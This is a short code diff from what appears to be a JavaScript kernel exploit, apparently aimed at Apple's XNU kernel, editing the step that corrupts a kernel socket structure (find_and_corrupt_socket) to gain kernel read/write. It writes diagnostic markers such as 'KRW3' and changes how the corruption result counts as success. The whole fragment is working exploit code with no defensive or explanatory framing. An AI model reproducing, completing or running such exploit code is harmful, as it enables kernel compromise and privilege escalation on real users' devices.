@@ -1436,8 +1436,9 @@
             let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
             uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n); // "KRW3" — after find_and_corrupt
             uwrite64(_marker_surface + 0x3F68n, fac_result); // diag: result
-            if (fac_result == KERN_SUCCESS) {
-              success = true;
+            // fac_result: 0n=KERN_SUCCESS, -1n=not found — use arithmetic check
+            success = fac_result + 1n; // 0n+1n=1n (truthy), -1n+1n=0n (falsy)
+            if (success) {
               break;
             }
           }
